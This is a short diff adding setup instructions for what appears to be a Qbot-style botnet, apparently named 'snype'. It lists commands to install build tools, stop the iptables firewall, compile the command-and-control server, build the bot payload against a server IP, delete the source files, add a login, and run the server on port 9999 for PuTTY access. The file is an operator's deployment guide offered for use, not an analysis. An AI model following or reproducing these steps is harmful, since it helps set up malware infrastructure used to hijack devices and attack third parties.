@@ -1,0 +1,22 @@
+Edit the bot.c file with server ip			 
+
+#Run yum install python-paramiko nano screen gcc perl wget lbzip unzip -y 
+
+#Run service httpd restart 
+#Run service iptables stop 
+
+#Run gcc snype.c -o snype -pthread 
+
+#Run python snype.py bot.c SERVER_IP 
+
+#Run rm -rf snype.c; rm -rf snype.py 
+
+#Run echo Ryan qbot >>User_login.txt 
+(USERNAME HAS TO BE SAME LENGHT / LONGER THEN PASS)
+
+#Run screen -S snype 
+#Run ./snype  158 850 9999 
+
+NOW PRESS CRTL A+D
+
+LOGIN WITH PUTTY RAW PORT = default(9999) 
